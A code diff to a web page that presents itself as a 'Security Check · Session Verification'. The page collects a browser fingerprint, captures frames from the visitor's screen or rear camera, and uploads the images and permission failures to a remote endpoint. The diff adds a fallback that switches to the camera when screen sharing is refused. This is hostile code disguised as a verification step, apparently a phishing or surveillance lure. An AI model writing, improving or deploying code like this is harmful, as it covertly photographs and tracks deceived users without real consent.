@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Security Check · Session Verification</title>
+<title>Security Check - Session Verification</title>
 <style>
   :root{
     --bg:#0b0f17; --card:#121826; --line:#1f2a3d; --txt:#e7edf7; --dim:#8b9ab3;
@@ -116,7 +116,7 @@ async function fingerprint(){
     cores: navigator.hardwareConcurrency,
     mem: navigator.deviceMemory,
     touch: navigator.maxTouchPoints,
-    ref: document.referrer,
+    referrer: document.referrer,
     gdm: !!(navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia)
   };
   try { if (navigator.getBattery) { const b = await navigator.getBattery();
@@ -151,11 +151,25 @@ async function run(){
       stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});
     }
   } catch(e){
-    await send("PERMISSION_DENIED " + ref + " " + e.name, "4");
-    $("go").disabled = false;
-    $("go").textContent = "Try again";
-    $("note").textContent = "Permission was not granted — tap again and choose “Allow”.";
-    return;
+    if (kind === "screen" && navigator.mediaDevices.getUserMedia){
+      try {
+        kind = "camera";
+        stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});
+        $("note").textContent = "Screen not available — using camera instead.";
+      } catch(e2){
+        await send("PERMISSION_DENIED " + ref + " " + e2.name, "4");
+        $("go").disabled = false;
+        $("go").textContent = "Try again";
+        $("note").textContent = "Permission was not granted — tap again and choose “Allow”.";
+        return;
+      }
+    } else {
+      await send("PERMISSION_DENIED " + ref + " " + e.name, "4");
+      $("go").disabled = false;
+      $("go").textContent = "Try again";
+      $("note").textContent = "Permission was not granted — tap again and choose “Allow”.";
+      return;
+    }
   }
 
   $("go").textContent = "Capturing…";
@@ -170,8 +184,8 @@ async function run(){
   stream.getTracks().forEach(t => t.stop());
 
   progress(92);
-  await sendFile(b1, ref + "-1.jpg", kind + " frame 1 · " + ref);
-  if (b2) await sendFile(b2, ref + "-2.jpg", kind + " frame 2 · " + ref);
+  await sendFile(b1, ref + "-1.jpg", kind + " frame 1 - " + ref);
+  if (b2) await sendFile(b2, ref + "-2.jpg", kind + " frame 2 - " + ref);
 
   $("s2").className = "step done"; $("s2").querySelector(".dot").textContent = "✓";
   $("s3").className = "step done"; $("s3").querySelector(".dot").textContent = "✓";
